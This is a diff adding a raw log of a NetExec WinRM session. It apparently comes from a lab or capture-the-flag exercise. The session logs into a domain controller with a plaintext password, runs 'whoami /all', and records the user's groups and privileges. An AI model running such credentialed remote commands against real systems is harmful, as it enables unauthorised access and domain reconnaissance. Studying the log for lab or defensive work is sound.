@@ -1,0 +1,47 @@
+$ nxc winrm 10.1.239.67 -u schlop -p "Pwn3d!Schlop2026" -x "whoami /all"
+WINRM                    10.1.239.67     5985   DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:kitsune.local) 
+WINRM                    10.1.239.67     5985   DC01             [+] kitsune.local\schlop:Pwn3d!Schlop2026 (Pwn3d!)
+WINRM                    10.1.239.67     5985   DC01             [-] Execute command failed, current user: 'kitsune.local\schlop' has no 'Invoke' rights to execute command (shell type: cmd)
+WINRM                    10.1.239.67     5985   DC01             [+] Executed command (shell type: powershell)
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             USER INFORMATION
+WINRM                    10.1.239.67     5985   DC01             ----------------
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             User Name      SID
+WINRM                    10.1.239.67     5985   DC01             ============== ==============================================
+WINRM                    10.1.239.67     5985   DC01             kitsune\schlop S-1-5-21-3773590124-4237107295-2360938966-1105
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             GROUP INFORMATION
+WINRM                    10.1.239.67     5985   DC01             -----------------
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             Group Name                                  Type             SID          Attributes
+WINRM                    10.1.239.67     5985   DC01             =========================================== ================ ============ ==================================================
+WINRM                    10.1.239.67     5985   DC01             Everyone                                    Well-known group S-1-1-0      Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             BUILTIN\Remote Management Users             Alias            S-1-5-32-580 Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             BUILTIN\Users                               Alias            S-1-5-32-545 Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             BUILTIN\Certificate Service DCOM Access     Alias            S-1-5-32-574 Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             BUILTIN\Pre-Windows 2000 Compatible Access  Alias            S-1-5-32-554 Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             NT AUTHORITY\NETWORK                        Well-known group S-1-5-2      Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             NT AUTHORITY\Authenticated Users            Well-known group S-1-5-11     Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             NT AUTHORITY\This Organization              Well-known group S-1-5-15     Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             NT AUTHORITY\NTLM Authentication            Well-known group S-1-5-64-10  Mandatory group, Enabled by default, Enabled group
+WINRM                    10.1.239.67     5985   DC01             Mandatory Label\Medium Plus Mandatory Level Label            S-1-16-8448
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             PRIVILEGES INFORMATION
+WINRM                    10.1.239.67     5985   DC01             ----------------------
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             Privilege Name                Description                    State
+WINRM                    10.1.239.67     5985   DC01             ============================= ============================== =======
+WINRM                    10.1.239.67     5985   DC01             SeMachineAccountPrivilege     Add workstations to domain     Enabled
+WINRM                    10.1.239.67     5985   DC01             SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+WINRM                    10.1.239.67     5985   DC01             SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             USER CLAIMS INFORMATION
+WINRM                    10.1.239.67     5985   DC01             -----------------------
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             User claims unknown.
+WINRM                    10.1.239.67     5985   DC01             
+WINRM                    10.1.239.67     5985   DC01             Kerberos support for Dynamic Access Control on this device has been disabled.
